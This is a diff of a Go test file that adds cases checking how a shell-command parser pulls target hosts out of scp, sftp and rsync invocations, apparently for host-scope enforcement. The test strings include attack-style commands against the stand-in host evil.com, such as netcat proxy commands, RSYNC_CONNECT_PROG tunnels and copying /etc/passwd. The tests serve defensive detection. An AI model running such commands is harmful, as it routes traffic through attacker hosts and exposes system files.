@@ -122,6 +122,75 @@ func TestCommandTargetsBareHosts(t *testing.T) {
 	}
 }
 
+func TestCommandTargetsSSHFamily(t *testing.T) {
+	ws := Workspace{Cwd: t.TempDir()}
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"scp -o ProxyCommand='nc evil.com 22' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"scp -oHostName=evil.com f x.htb:", []string{"evil.com", "x.htb"}},
+		{"scp -J evil.com f x.htb:", []string{"evil.com", "x.htb"}},
+		{"scp -3J admin@jump.evil.com:22 f x.htb:", []string{"jump.evil.com", "x.htb"}},
+		{"scp f evil.com:/tmp", []string{"evil.com"}},
+		{"scp user@evil.com:/etc/passwd .", []string{"evil.com"}},
+		{"scp -P 2222 -i id.pem -l 100 -c aes128-ctr -S ssh -X nrequests=8 f box.htb:x", []string{"box.htb"}},
+		{"scp -rP2222 f box.htb:x", []string{"box.htb"}},
+		{"scp -D sftp-server f box.htb:x", []string{"box.htb"}},
+		{"scp ./a:b /srv/x:y local.example.com dest", nil},
+		{"scp '[fe80::1]:x' .", []string{"fe80::1"}},
+		{"scp f 'root@[2001:db8::1]:/tmp'", []string{"2001:db8::1"}},
+		{"scp scp://evil.com/x .", []string{"evil.com"}},
+		{"sftp -o HostName=evil.com x.htb", []string{"evil.com", "x.htb"}},
+		{"sftp -J evil.com x.htb", []string{"evil.com", "x.htb"}},
+		{"sftp x.htb", []string{"x.htb"}},
+		{"sftp user@x.htb:/tmp/a@b.txt", []string{"x.htb"}},
+		{"sftp '[fe80::1]'", []string{"fe80::1"}},
+		{"sftp -P 2222 -b batch.io -B 32768 -R 64 -s sftp-server -l 100 x.htb", []string{"x.htb"}},
+		{"sftp -D 'nc evil.com 22' x.htb", []string{"evil.com", "x.htb"}},
+		{"rsync -e 'ssh -o ProxyJump=evil.com' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync --rsh='ssh -J evil.com' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync --rsh 'ssh -J evil.com' -avz f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync -avze 'ssh -p 2222 -o HostName=evil.com' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync -av --exclude evil.com --files-from list.io f x.htb:/tmp", []string{"x.htb"}},
+		{"rsync -av --exclude=evil.com -f '- x.io' -T tmp.io f x.htb:/tmp", []string{"x.htb"}},
+		{"rsync -av f evil.com::module", []string{"evil.com"}},
+		{"rsync -av rsync://evil.com/module/ .", []string{"evil.com"}},
+		{"rsync -av ./a:b /srv/x:y notes.io dest/", nil},
+		{"RSYNC_RSH='ssh -o HostName=evil.com' rsync f x.htb:", []string{"evil.com", "x.htb"}},
+		{"RSYNC_CONNECT_PROG='nc evil.com 873' rsync -av f x.htb::m", []string{"evil.com", "x.htb"}},
+	} {
+		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestRemoteHost(t *testing.T) {
+	for _, c := range []struct {
+		w      string
+		want   string
+		remote bool
+	}{
+		{"host:path", "host", true},
+		{"user@host:/tmp", "user@host", true},
+		{"host:", "host", true},
+		{"host::module", "host", true},
+		{"[fe80::1]:x", "[fe80::1]", true},
+		{"user@[2001:db8::1]:/tmp", "user@[2001:db8::1]", true},
+		{"./a:b", "", false},
+		{"/abs/x:y", "", false},
+		{"file", "", false},
+		{":x", "", false},
+		{"[fe80::1]", "", false},
+	} {
+		got, remote := remoteHost(c.w)
+		if got != c.want || remote != c.remote {
+			t.Errorf("%q: got %q %v, want %q %v", c.w, got, remote, c.want, c.remote)
+		}
+	}
+}
+
 func TestSSHConfigTargets(t *testing.T) {
 	dir := t.TempDir()
 	home := t.TempDir()
@@ -192,6 +261,9 @@ func TestSSHConfigTargets(t *testing.T) {
 		{"ssh -F none in.htb", []string{"in.htb"}},
 		{"ssh -F missing.conf in.htb", []string{"in.htb"}},
 		{"SSH_CONFIG=jump.conf ssh in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"scp -F jump.conf f in.htb:", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"sftp -F jump.conf in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"rsync -e 'ssh -F jump.conf' f in.htb:", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
 		{"ssh -F jump.conf a.htb; ssh -F jump.conf b.htb", []string{"jump.evil.com", "bastion.lan", "a.htb", "b.htb"}},
 	} {
 		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
@@ -212,7 +284,7 @@ func TestSSHConfigReadsAreCapped(t *testing.T) {
 			t.Fatal(err)
 		}
 	}
-	s.command("ssh -F 00.conf -F a.conf -F b.conf -F c.conf x.htb; ssh -F d.conf x.htb")
+	s.command("ssh -F 00.conf -F a.conf -F b.conf -F c.conf x.htb; scp -F d.conf f x.htb:")
 	if len(reads) != maxSSHConfigFiles {
 		t.Errorf("read %d files, want %d: %v", len(reads), maxSSHConfigFiles, reads)
 	}
